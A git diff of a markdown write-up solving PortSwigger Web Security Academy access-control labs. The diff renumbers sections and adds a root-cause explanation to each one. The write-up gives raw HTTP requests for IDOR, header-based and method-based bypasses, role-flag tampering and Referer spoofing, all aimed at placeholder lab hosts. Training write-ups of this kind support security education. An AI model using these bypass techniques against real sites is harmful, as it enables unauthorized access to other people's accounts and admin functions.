@@ -43,6 +43,9 @@ Host: <lab-id>.web-security-academy.net
 
 The server responds `302 Found` redirecting back to `/administrator-panel`, and the user list no longer contains `carlos`.
 
+
+
+Root cause: Admin panel has no authorization check at all; knowing its path is enough to access and use it.
 </details>
 
 ---
@@ -91,6 +94,9 @@ GET /admin-jufne8/delete?username=carlos HTTP/1.1
 Host: <lab-id>.web-security-academy.net
 ```
 
+
+
+Root cause: Admin panel URL leaked in client-side JavaScript; the panel itself performs no authorization check. Obscurity is not authorization.
 </details>
 
 ---
@@ -131,6 +137,9 @@ Host: <lab-id>.web-security-academy.net
 Cookie: session=<wiener's session>; Admin=true
 ```
 
+
+
+Root cause: Server trusts a client-supplied role flag instead of deriving the role from the session.
 </details>
 
 ---
@@ -169,20 +178,190 @@ Host: <lab-id>.web-security-academy.net
 Cookie: session=<wiener's session>
 ```
 
+
+
+Root cause: Profile-update endpoint accepts a roleId field from the client and applies it without an authorization check.
 </details>
 
 ---
 
 <details>
-<summary>5. URL-based access control can be circumvented</summary>
+<summary>5. User ID controlled by request parameter</summary>
 
 **Screenshots:**
 
-![Burp Repeater X-Original-URL: /admin bypass](images/05-url-based-access-control-bypass/01-burp-repeater.png)
-![Response body access denied](images/05-url-based-access-control-bypass/02-access-denied.png)
-![Response body access denied retry](images/05-url-based-access-control-bypass/03-access-denied-2.png)
-![Admin panel Users wiener & carlos bypass successful](images/05-url-based-access-control-bypass/04-admin-panel.png)
-![Final state after URL-based access control bypass](images/05-url-based-access-control-bypass/05-completed.png)
+![Login page login as wiener](images/05-user-id-request-parameter/01-login.png)
+![My Account wiener's own API key baseline](images/05-user-id-request-parameter/02-my-account-wiener.png)
+![Burp Repeater GET /my-account?id=carlos returns carlos](images/05-user-id-request-parameter/03-burp-idor.png)
+![My Account wiener account page email form](images/05-user-id-request-parameter/04-my-account.png)
+![carlos API key obtained](images/05-user-id-request-parameter/05-completed.png)
+
+The server returns whichever account the client asks for, without checking that the session owns that ID. This is horizontal privilege escalation via IDOR.
+
+Login as `wiener:peter`. The account page at `/my-account?id=wiener` shows `wiener`'s API key. Changing the parameter to `carlos` returns `carlos`'s data:
+
+```
+GET /my-account?id=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
+
+The response contains `carlos`'s API key. Submit it to solve the lab.
+
+
+
+Root cause: Server returns whichever account the client asks for without checking that the session owns that ID (horizontal privilege escalation via IDOR).
+</details>
+
+---
+
+<details>
+<summary>6. User ID controlled by request parameter, with unpredictable user IDs</summary>
+
+**Screenshots:**
+
+![Login page login as wiener](images/06-user-id-unpredictable/01-login.png)
+![My Account wiener's API key baseline](images/06-user-id-unpredictable/02-my-account-wiener.png)
+![Blog post find carlos's post](images/06-user-id-unpredictable/03-blog-post.png)
+![Blog search for carlos's GUID](images/06-user-id-unpredictable/04-blog-search-carlos.png)
+![Burp HTTP history GET /blogs?userId=<carlos GUID>](images/06-user-id-unpredictable/05-burp-blogs.png)
+![Burp HTTP history GET /my-account?id=<wiener GUID>](images/06-user-id-unpredictable/06-burp-myaccount.png)
+![Burp Repeater my-account with wiener's GUID](images/06-user-id-unpredictable/07-burp-repeater-wiener.png)
+![Burp Repeater my-account with carlos's GUID returns carlos API key](images/06-user-id-unpredictable/08-burp-repeater-carlos.png)
+![My Account submit carlos API key Answer field](images/06-user-id-unpredictable/09-submit-solution.png)
+![my-account after submit](images/06-user-id-unpredictable/10-completed.png)
+
+Unpredictable IDs only help while they stay secret. The GUID was disclosed elsewhere (in a blog post by `carlos`), and ownership was still never checked.
+
+Login as `wiener:peter`. Find `carlos`'s blog post and extract `carlos`'s GUID. Request `/my-account?id=<carlos-GUID>`:
+
+```
+GET /my-account?id=<carlos-GUID> HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
+
+The response returns `carlos`'s account data including the API key. Submit it to solve the lab.
+
+
+
+Root cause: Ownership never checked even though IDs are unpredictable; the GUID was disclosed elsewhere and used directly.
+</details>
+
+---
+
+<details>
+<summary>7. User ID controlled by request parameter with data leakage in redirect</summary>
+
+**Screenshots:**
+
+![Login page login as wiener](images/07-user-id-data-leak-redirect/01-login.png)
+![My Account wiener's API key baseline](images/07-user-id-data-leak-redirect/02-my-account-wiener.png)
+![Burp HTTP history login & my-account](images/07-user-id-data-leak-redirect/03-burp-proxy.png)
+![Burp Repeater GET /my-account?id=carlos leaks data in redirect](images/07-user-id-data-leak-redirect/04-burp-idor-redirect.png)
+![My Account submit carlos API key Answer field](images/07-user-id-data-leak-redirect/05-submit-solution.png)
+![my-account after submit](images/07-user-id-data-leak-redirect/06-completed.png)
+
+The redirect chain itself leaked the victim's account data to an unauthenticated owner check that never ran.
+
+Login as `wiener:peter`. Request `/my-account?id=carlos` - the server follows an internal redirect that includes `carlos`'s API key in the response before the access-control check runs:
+
+```
+GET /my-account?id=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
+
+The response body contains `carlos`'s API key in the redirect location or body. Submit it to solve the lab.
+
+
+
+Root cause: Redirect chain leaks victim's account data before the access-control check runs.
+</details>
+
+---
+
+<details>
+<summary>8. User ID controlled by request parameter with password disclosure</summary>
+
+**Screenshots:**
+
+![Login page login as wiener](images/08-user-id-password-disclosure/01-login.png)
+![My Account wiener with password field](images/08-user-id-password-disclosure/02-my-account-wiener.png)
+![View source my-account change-email form](images/08-user-id-password-disclosure/03-view-source.png)
+![My Account administrator view source password disclosed](images/08-user-id-password-disclosure/04-account-administrator.png)
+![My Account /my-account?id=administrator](images/08-user-id-password-disclosure/05-my-account-administrator.png)
+![Login page login as administrator](images/08-user-id-password-disclosure/06-login-administrator.png)
+![My Account administrator update password](images/08-user-id-password-disclosure/07-account-administrator-2.png)
+![Admin panel Users wiener & carlos](images/08-user-id-password-disclosure/08-admin-panel.png)
+![password disclosure](images/08-user-id-password-disclosure/09-completed.png)
+
+Horizontal access to another account's page exposed that account's password in client-visible markup.
+
+Login as `wiener:peter`. Inspect the source of `/my-account?id=wiener` - the change-email form contains a hardcoded password for `wiener` (`wiener:peter`). Then request `/my-account?id=administrator`:
+
+```
+GET /my-account?id=administrator HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<wiener's session>
+```
+
+The response source discloses `administrator`'s password. Log in as `administrator`, access the admin panel, and delete `carlos`:
+
+```
+GET /admin/delete?username=carlos HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+Cookie: session=<administrator's session>
+```
+
+
+
+Root cause: Horizontal access to another account's page exposes that account's password in client-visible markup.
+</details>
+
+---
+
+<details>
+<summary>9. Insecure direct object references</summary>
+
+**Screenshots:**
+
+![Live chat start conversation with Hal Pline](images/09-insecure-direct-object-references/01-live-chat.png)
+![Burp HTTP history GET /download-transcript/2.txt](images/09-insecure-direct-object-references/02-burp-history.png)
+![Transcript 2.txt own chat log](images/09-insecure-direct-object-references/03-transcript-2.png)
+![Enumerate /download-transcript/4.txt 400 No transcript](images/09-insecure-direct-object-references/04-transcript-4-no-transcript.png)
+![Transcript 1.txt carlos password disclosed](images/09-insecure-direct-object-references/05-transcript-1-password.png)
+![Login page login as carlos](images/09-insecure-direct-object-references/06-login-carlos.png)
+![logged in as carlos](images/09-insecure-direct-object-references/07-completed.png)
+
+Transcript filenames were predictable sequential numbers and ownership was never checked - classic IDOR.
+
+Open the live chat and send a message to `Hal Pline`. The transcript download request is `GET /download-transcript/2.txt`, returning your own chat log. Enumerating filenames: `/download-transcript/4.txt` returns `400 "No transcript"`, but `/download-transcript/1.txt` returns `carlos`'s password (`n3ifhaceflodiuodvsco`).
+
+```
+GET /download-transcript/1.txt HTTP/1.1
+Host: <lab-id>.web-security-academy.net
+```
+
+Log out, then log in as `carlos` with the disclosed password.
+
+
+
+Root cause: Predictable sequential object identifiers; ownership never checked when serving the referenced object.
+</details>
+
+---
+
+<details>
+<summary>10. URL-based access control can be circumvented</summary>
+
+**Screenshots:**
+
+![Burp Repeater X-Original-URL: /admin bypass](images/10-url-based-access-control-bypass/01-burp-repeater.png)
+![Response body access denied](images/10-url-based-access-control-bypass/02-access-denied.png)
+![Response body access denied retry](images/10-url-based-access-control-bypass/03-access-denied-2.png)
+![Admin panel Users wiener & carlos bypass successful](images/10-url-based-access-control-bypass/04-admin-panel.png)
+![Final state after URL-based access control bypass](images/10-url-based-access-control-bypass/05-completed.png)
 
 Two components disagree on which URL was being requested. The check and the execution read different headers, so supplying `X-Original-Url: /admin` tricks the access-control check while the backend processes the admin path.
 
@@ -204,24 +383,27 @@ X-Original-Url: /admin/delete
 
 The check sees the root path `/` (allowed), but the backend executes `/admin/delete` and removes `carlos`, returning `302 Found` redirecting to `/admin`.
 
+
+
+Root cause: Two components disagree on which URL was requested; the check reads one header while the backend processes another.
 </details>
 
 ---
 
 <details>
-<summary>6. Method-based access control can be circumvented</summary>
+<summary>11. Method-based access control can be circumvented</summary>
 
 **Screenshots:**
 
-![Login page login as administrator](images/06-method-based-access-control-bypass/01-login-administrator.png)
-![My Account administrator logged in](images/06-method-based-access-control-bypass/02-account-administrator.png)
-![Burp HTTP history GET /admin & POST /admin-roles](images/06-method-based-access-control-bypass/03-burp-proxy.png)
-![Login page login as wiener](images/06-method-based-access-control-bypass/04-login-wiener.png)
-![My Account wiener with session cookie](images/06-method-based-access-control-bypass/05-account-wiener.png)
-![Burp Repeater POST /admin-roles request](images/06-method-based-access-control-bypass/06-burp-repeater.png)
-![Burp Repeater GET /admin-roles?username=wiener&action=upgrade 302](images/06-method-based-access-control-bypass/07-burp-upgrade.png)
-![wiener promoted to admin My Account](images/06-method-based-access-control-bypass/08-completed.png)
-![admin panel accessible](images/06-method-based-access-control-bypass/09-completed-admin-panel.png)
+![Login page login as administrator](images/11-method-based-access-control-bypass/01-login-administrator.png)
+![My Account administrator logged in](images/11-method-based-access-control-bypass/02-account-administrator.png)
+![Burp HTTP history GET /admin & POST /admin-roles](images/11-method-based-access-control-bypass/03-burp-proxy.png)
+![Login page login as wiener](images/11-method-based-access-control-bypass/04-login-wiener.png)
+![My Account wiener with session cookie](images/11-method-based-access-control-bypass/05-account-wiener.png)
+![Burp Repeater POST /admin-roles request](images/11-method-based-access-control-bypass/06-burp-repeater.png)
+![Burp Repeater GET /admin-roles?username=wiener&action=upgrade 302](images/11-method-based-access-control-bypass/07-burp-upgrade.png)
+![wiener promoted to admin My Account](images/11-method-based-access-control-bypass/08-completed.png)
+![admin panel accessible](images/11-method-based-access-control-bypass/09-completed-admin-panel.png)
 
 Authorization was bound to the expected HTTP method. Changing the method skipped the check while the action still executed.
 
@@ -237,158 +419,9 @@ Cookie: session=<wiener's session>
 
 The server responds `302 Found` and promotes `wiener` to administrator. `wiener` can now access the admin panel.
 
-</details>
 
----
 
-<details>
-<summary>7. User ID controlled by request parameter</summary>
-
-**Screenshots:**
-
-![Login page login as wiener](images/07-user-id-request-parameter/01-login.png)
-![My Account wiener's own API key baseline](images/07-user-id-request-parameter/02-my-account-wiener.png)
-![Burp Repeater GET /my-account?id=carlos returns carlos](images/07-user-id-request-parameter/03-burp-idor.png)
-![My Account wiener account page email form](images/07-user-id-request-parameter/04-my-account.png)
-![carlos API key obtained](images/07-user-id-request-parameter/05-completed.png)
-
-The server returns whichever account the client asks for, without checking that the session owns that ID. This is horizontal privilege escalation via IDOR.
-
-Login as `wiener:peter`. The account page at `/my-account?id=wiener` shows `wiener`'s API key. Changing the parameter to `carlos` returns `carlos`'s data:
-
-```
-GET /my-account?id=carlos HTTP/1.1
-Host: <lab-id>.web-security-academy.net
-Cookie: session=<wiener's session>
-```
-
-The response contains `carlos`'s API key. Submit it to solve the lab.
-
-</details>
-
----
-
-<details>
-<summary>8. User ID controlled by request parameter, with unpredictable user IDs</summary>
-
-**Screenshots:**
-
-![Login page login as wiener](images/08-user-id-unpredictable/01-login.png)
-![My Account wiener's API key baseline](images/08-user-id-unpredictable/02-my-account-wiener.png)
-![Blog post find carlos's post](images/08-user-id-unpredictable/03-blog-post.png)
-![Blog search for carlos's GUID](images/08-user-id-unpredictable/04-blog-search-carlos.png)
-![Burp HTTP history GET /blogs?userId=<carlos GUID>](images/08-user-id-unpredictable/05-burp-blogs.png)
-![Burp HTTP history GET /my-account?id=<wiener GUID>](images/08-user-id-unpredictable/06-burp-myaccount.png)
-![Burp Repeater my-account with wiener's GUID](images/08-user-id-unpredictable/07-burp-repeater-wiener.png)
-![Burp Repeater my-account with carlos's GUID returns carlos API key](images/08-user-id-unpredictable/08-burp-repeater-carlos.png)
-![My Account submit carlos API key Answer field](images/08-user-id-unpredictable/09-submit-solution.png)
-![my-account after submit](images/08-user-id-unpredictable/10-completed.png)
-
-Unpredictable IDs only help while they stay secret. The GUID was disclosed elsewhere (in a blog post by `carlos`), and ownership was still never checked.
-
-Login as `wiener:peter`. Find `carlos`'s blog post and extract `carlos`'s GUID. Request `/my-account?id=<carlos-GUID>`:
-
-```
-GET /my-account?id=<carlos-GUID> HTTP/1.1
-Host: <lab-id>.web-security-academy.net
-Cookie: session=<wiener's session>
-```
-
-The response returns `carlos`'s account data including the API key. Submit it to solve the lab.
-
-</details>
-
----
-
-<details>
-<summary>9. User ID controlled by request parameter with data leakage in redirect</summary>
-
-**Screenshots:**
-
-![Login page login as wiener](images/09-user-id-data-leak-redirect/01-login.png)
-![My Account wiener's API key baseline](images/09-user-id-data-leak-redirect/02-my-account-wiener.png)
-![Burp HTTP history login & my-account](images/09-user-id-data-leak-redirect/03-burp-proxy.png)
-![Burp Repeater GET /my-account?id=carlos leaks data in redirect](images/09-user-id-data-leak-redirect/04-burp-idor-redirect.png)
-![My Account submit carlos API key Answer field](images/09-user-id-data-leak-redirect/05-submit-solution.png)
-![my-account after submit](images/09-user-id-data-leak-redirect/06-completed.png)
-
-The redirect chain itself leaked the victim's account data to an unauthenticated owner check that never ran.
-
-Login as `wiener:peter`. Request `/my-account?id=carlos` - the server follows an internal redirect that includes `carlos`'s API key in the response before the access-control check runs:
-
-```
-GET /my-account?id=carlos HTTP/1.1
-Host: <lab-id>.web-security-academy.net
-Cookie: session=<wiener's session>
-```
-
-The response body contains `carlos`'s API key in the redirect location or body. Submit it to solve the lab.
-
-</details>
-
----
-
-<details>
-<summary>10. User ID controlled by request parameter with password disclosure</summary>
-
-**Screenshots:**
-
-![Login page login as wiener](images/10-user-id-password-disclosure/01-login.png)
-![My Account wiener with password field](images/10-user-id-password-disclosure/02-my-account-wiener.png)
-![View source my-account change-email form](images/10-user-id-password-disclosure/03-view-source.png)
-![My Account administrator view source password disclosed](images/10-user-id-password-disclosure/04-account-administrator.png)
-![My Account /my-account?id=administrator](images/10-user-id-password-disclosure/05-my-account-administrator.png)
-![Login page login as administrator](images/10-user-id-password-disclosure/06-login-administrator.png)
-![My Account administrator update password](images/10-user-id-password-disclosure/07-account-administrator-2.png)
-![Admin panel Users wiener & carlos](images/10-user-id-password-disclosure/08-admin-panel.png)
-![password disclosure](images/10-user-id-password-disclosure/09-completed.png)
-
-Horizontal access to another account's page exposed that account's password in client-visible markup.
-
-Login as `wiener:peter`. Inspect the source of `/my-account?id=wiener` - the change-email form contains a hardcoded password for `wiener` (`wiener:peter`). Then request `/my-account?id=administrator`:
-
-```
-GET /my-account?id=administrator HTTP/1.1
-Host: <lab-id>.web-security-academy.net
-Cookie: session=<wiener's session>
-```
-
-The response source discloses `administrator`'s password. Log in as `administrator`, access the admin panel, and delete `carlos`:
-
-```
-GET /admin/delete?username=carlos HTTP/1.1
-Host: <lab-id>.web-security-academy.net
-Cookie: session=<administrator's session>
-```
-
-</details>
-
----
-
-<details>
-<summary>11. Insecure direct object references</summary>
-
-**Screenshots:**
-
-![Live chat start conversation with Hal Pline](images/11-insecure-direct-object-references/01-live-chat.png)
-![Burp HTTP history GET /download-transcript/2.txt](images/11-insecure-direct-object-references/02-burp-history.png)
-![Transcript 2.txt own chat log](images/11-insecure-direct-object-references/03-transcript-2.png)
-![Enumerate /download-transcript/4.txt 400 No transcript](images/11-insecure-direct-object-references/04-transcript-4-no-transcript.png)
-![Transcript 1.txt carlos password disclosed](images/11-insecure-direct-object-references/05-transcript-1-password.png)
-![Login page login as carlos](images/11-insecure-direct-object-references/06-login-carlos.png)
-![logged in as carlos](images/11-insecure-direct-object-references/07-completed.png)
-
-Transcript filenames were predictable sequential numbers and ownership was never checked - classic IDOR.
-
-Open the live chat and send a message to `Hal Pline`. The transcript download request is `GET /download-transcript/2.txt`, returning your own chat log. Enumerating filenames: `/download-transcript/4.txt` returns `400 "No transcript"`, but `/download-transcript/1.txt` returns `carlos`'s password (`n3ifhaceflodiuodvsco`).
-
-```
-GET /download-transcript/1.txt HTTP/1.1
-Host: <lab-id>.web-security-academy.net
-```
-
-Log out, then log in as `carlos` with the disclosed password.
-
+Root cause: Authorization bound to the expected HTTP method; changing the method skips the check while the action still executes.
 </details>
 
 ---
@@ -425,6 +458,9 @@ action=upgrade&confirmed=true&username=wiener
 
 The server processes the upgrade without checking that `wiener`'s session authorized it. `wiener` is now an administrator.
 
+
+
+Root cause: Only an intermediate step checked authorization; jumping straight to the final step skips every check.
 </details>
 
 ---
@@ -459,4 +495,7 @@ Referer: https://<lab-id>.web-security-academy.net/admin
 
 The flawed access control only checks the `Referer`, sees `/admin`, and grants the upgrade. `wiener` is now an administrator.
 
+
+
+Root cause: Referer header is fully client-controlled; using it as an authorization signal lets any client forge the expected context.
 </details>
